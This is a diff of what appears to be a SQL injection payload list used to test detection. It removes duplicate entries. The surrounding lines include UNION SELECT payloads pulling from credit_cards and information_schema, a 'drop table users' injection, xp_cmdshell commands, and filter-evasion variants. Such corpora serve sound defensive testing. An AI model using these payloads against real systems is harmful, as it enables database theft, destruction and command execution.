@@ -88,7 +88,6 @@ TRUE DIV(SELECT ((ORD(LEFT
 ((1001)-1) union select 1,2,3,4 from credit_cards
 1001'-@a union select 1,2,3,4 from credit_cards-- -
 '1001'-@a union select 1,2,3,4 from credit_cards
-((1001)-1) union select 1,2,3,4 from credit_cards
 1001 rlike(-1)union select 1,2,3,4 from credit_cards
 ## 1001 ----1 union select 1,2,3,4 from credit_cards
 1001 or 'foo' union select 1,2,3,4 from credit_cards
@@ -247,7 +246,6 @@ _utf8'foo' union select * from foo
 REAL 1 union select * from foo
 1::REAL union select * from foo
 1::REAL::REAL union select * from foo
--1 union select @``"", table_name from information_schema.tables
 !~1 union select table_name from information_schema.tables
 -1 union select @a`from 1`, table_name from information_schema.tables
 version() union select table_name from information_schema.tables
@@ -363,7 +361,6 @@ sin(1)-1 group by 1 union select 1--
 \''; select 1; drop table users; --
 1; USE master; EXEC xp_cmdshell 'copy c:\SQLbcks\AdvWorks.bck
 1; EXECUTE AS LOGIN 'root'; GO xp_cmdshell 'whoami.exe' ; REVERT ;
-1; USE master; EXEC xp_cmdshell 'copy c:\SQLbcks\AdvWorks.bck
 1); USE master; EXEC xp_cmdshell 'copy c:\SQLbcks\AdvWorks.bck
 EXEC sp_add_job @job_name = 'TestJob';
 EXECUTE sp_add_job @job_name = 'TestJob';
@@ -374,12 +371,10 @@ EXECUTE sp_add_job @job_name = 'TestJob';
 (select 1) - 1 union all select 2 --
 ((select 1) - 1) + (select 1) union all select 2 --
 (select (select (select 1))) union all select 2 --
-(select (select (select 1))) union all select 2 --
 (select ((select (select 1))) union all select 2 --
 (select (select ((select 1))) union all select 2 --
 (select ((select 1 - (select 1))) union all select 2 --
 (select (select (((select 1))) union all select 2 --
-(select ((select (select 1))) union all select 2 --
 (select (((select (select 1))) union all select 2 --
 (select (select (1 - select 1))) union all select 2 --
 (select (select 1 - (select 1))) union all select 2 --
@@ -430,7 +425,6 @@ binary (false) union select table_name from information_schema.tables limit 1
 binary binary 1 union select table_name from information_schema.tables
 binary -1 union select table_name from information_schema.tables
 binary -(1) union select table_name from information_schema.tables
-binary (binary 1) union select table_name from information_schema.tables
 binary (binary 1) union select table_name from information_schema.tables
 \1=\1AND\1=\1;
 \%250=\-1AND\*1=\/1
